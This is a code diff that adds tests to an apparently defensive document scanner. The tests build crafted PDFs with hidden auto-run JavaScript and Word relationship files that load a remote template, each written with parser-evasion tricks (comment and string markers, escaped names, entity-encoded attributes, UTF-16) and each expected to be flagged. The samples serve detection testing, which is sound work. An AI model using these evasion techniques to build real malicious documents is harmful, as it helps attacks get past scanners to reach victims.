@@ -91,6 +91,45 @@ describe("StructuralScanner: PDF", () => {
   });
 });
 
+describe("StructuralScanner: PDF structure", () => {
+  const JS = "<< /S /JavaScript /JS (x) >>";
+  const hidden = "<< /Type /Catalog /OpenAction << /S /JavaScript >> >>";
+
+  it("reads stream only as a keyword after a dictionary, not inside a comment or string", async () => {
+    for (const marker of ["%stream\n", "%>>stream\n", "(>> stream\n) "]) {
+      expect(await scan(pdf(`<< /Type /Catalog ${marker} /OpenAction << /S /JavaScript >> %endstream\n >>`))).toBe("infected");
+    }
+  });
+  it("searches a stream body that holds objects of its own", async () => {
+    expect(await scan(pdf(stream("", Buffer.from(`\n9 0 obj\n${hidden}\nendobj\n`))))).toBe("infected");
+  });
+  it("recognises an object stream by an escaped, or omitted, type name", async () => {
+    const body = deflateSync(JS);
+    expect(await scan(pdf(CATALOG, stream("/Type /Obj#53tm /Filter /FlateDecode", body)))).toBe("infected");
+    expect(await scan(pdf(CATALOG, stream("/N 1 /First 4 /Filter /FlateDecode", body)))).toBe("infected");
+    expect(await scan(pdf(CATALOG, stream("/Type /ObjStm /K (obj) /F /FlateDecode", body)))).toBe("infected");
+  });
+  it("refuses an object stream whose encoding is not described in place", async () => {
+    const body = deflateSync(JS);
+    for (const dict of ["/Filter 5 0 R", "/Filter [ 5 0 R ]", "/Filter /FlateDecode /DecodeParms << /Predictor 12 >>"]) {
+      expect(await scan(pdf(CATALOG, stream(`/Type /ObjStm ${dict}`, body)))).toBe("error");
+    }
+  });
+  it("passes a linearised file with a link, page content and an image (control)", async () => {
+    expect(
+      await scan(
+        pdf(
+          "<< /Linearized 1 /L 999 /N 1 /O 3 /H [ 1 2 ] >>",
+          "<< /Type /Annot /Subtype /Link /A << /S /URI /URI (https://example.com/a\\)b%20c) >> >>",
+          stream("/Filter /FlateDecode /N 3", deflateSync("BT (stream) Tj ET")),
+          stream("/Subtype /Image /Filter /DCTDecode", Buffer.from([0xff, 0xd8, 0x2f, 0x4a, 0x53, 0x20, 0xff, 0xd9])),
+          stream("/Type /ObjStm /N 1 /First 4 /Filter /FlateDecode /DecodeParms << /Predictor 1 >>", deflateSync("<< /Type /Page >>")),
+        ),
+      ),
+    ).toBe("clean");
+  });
+});
+
 describe("StructuralScanner: Office (OOXML)", () => {
   it("passes a plain docx, external hyperlinks included (control)", async () => {
     expect(await scan(docx({
@@ -101,6 +140,19 @@ describe("StructuralScanner: Office (OOXML)", () => {
     expect(await scan(docx({
       "word/_rels/settings.xml.rels": rels(`<Relationship Id="r1" Type="${REL}/attachedTemplate" Target="https://evil.test/t.dotm" TargetMode="External"/>`),
     }))).toBe("infected");
+  });
+  it("reads relationships however the XML is written", async () => {
+    const target = "https://example.com/t.dotm";
+    const variants = [
+      rels(`<Relationship Id='r1' Type='${REL}/attachedTemplate' Target='${target}' TargetMode='External'/>`),
+      rels(`<Relationship Id="r1" Target="a>b" Type = "${REL}/attachedTemplate" TargetMode = "Extern&#97;l"/>`),
+    ];
+    for (const xml of variants) {
+      expect(await scan(docx({ "word/_rels/settings.xml.rels": xml }))).toBe("infected");
+    }
+    const utf16 = new ZipWriter(1024 * 1024);
+    utf16.addEntry("word/_rels/settings.xml.rels", Buffer.from("\ufeff" + variants[0], "utf16le"));
+    expect(await scan(Uint8Array.from(utf16.finish()))).toBe("infected");
   });
   it("refuses an embedded OLE object", async () => {
     expect(await scan(docx({ "word/embeddings/oleObject1.bin": "OLE" }))).toBe("infected");
